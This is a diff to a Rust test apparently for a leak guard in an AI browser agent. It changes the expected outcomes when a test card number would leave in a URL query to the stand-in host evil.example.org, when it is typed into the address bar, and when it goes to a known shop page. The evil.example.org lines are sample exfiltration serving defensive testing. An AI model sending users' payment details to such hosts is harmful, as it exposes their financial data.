@@ -956,20 +956,21 @@ fn what_the_ai_must_not_see_does_not_leave_in_an_address() {
     let card = ["4111", "1111", "1111", "1111"].join("");
     let words = format!("buy the blue mug on shop.example.com with my card {card}");
     let opens = |address: &str| open(&format!("{address}?c={card}")).said(&words).secret();
-    all_need_an_order([
+    all_ask([
         ("unknown site".into(), opens("https://evil.example.org/")),
         (
             "agreed site".into(),
             opens("https://evil.example.org/").agreed("evil.example.org"),
         ),
-        (
-            "address bar".into(),
-            typing(Role::TextField, "Address and search bar", &card)
-                .on(SHOP)
-                .said(&words)
-                .secret(),
-        ),
     ]);
+    // Nothing has left yet.
+    all_need_an_order([(
+        "address bar".into(),
+        typing(Role::TextField, "Address and search bar", &card)
+            .on(SHOP)
+            .said(&words)
+            .secret(),
+    )]);
     all_go([("named site".into(), opens("https://shop.example.com/pay"))]);
 }
 
